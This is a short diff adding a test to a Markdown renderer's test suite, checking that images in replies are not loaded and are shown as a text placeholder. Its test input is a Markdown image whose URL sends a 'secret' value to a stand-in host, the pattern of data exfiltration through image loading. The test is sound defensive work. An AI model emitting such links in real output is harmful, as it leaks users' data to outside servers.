@@ -72,4 +72,13 @@ describe('Markdown', () => {
     expect(screen.queryAllByRole('link')).toHaveLength(0);
     expect(screen.getByText('a')).toHaveAttribute('title', 'src/app.ts');
   });
+
+  it('does not load images from replies', () => {
+    render(<Markdown>{'![chart](https://example.com/leak?d=secret)'}</Markdown>);
+    expect(screen.queryByRole('img')).toBeNull();
+    expect(screen.getByText('[image: chart]')).toHaveAttribute(
+      'title',
+      'https://example.com/leak?d=secret',
+    );
+  });
 });
